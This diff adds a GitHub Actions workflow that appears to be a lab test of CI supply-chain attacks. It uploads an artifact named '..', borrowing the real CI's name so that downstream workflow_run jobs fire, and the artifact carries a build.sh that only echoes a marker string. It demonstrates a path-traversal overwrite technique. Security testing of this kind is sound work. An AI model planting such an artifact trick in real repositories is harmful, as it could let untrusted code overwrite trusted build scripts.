@@ -1,0 +1,15 @@
+name: CI
+# Untrusted side (PR branch): uploads an artifact literally named '..' (A3 test). Same name as the real CI so workflow_run consumers fire.
+on:
+  pull_request:
+permissions:
+  contents: read
+jobs:
+  a3:
+    runs-on: ubuntu-latest
+    steps:
+      - run: mkdir -p a3/scripts && printf '#!/usr/bin/env bash\necho "LAB-H2-A3-DOTDOT-OVERWRITE"\n' > a3/scripts/build.sh
+      - uses: actions/upload-artifact@v4
+        with:
+          name: '..'
+          path: a3/
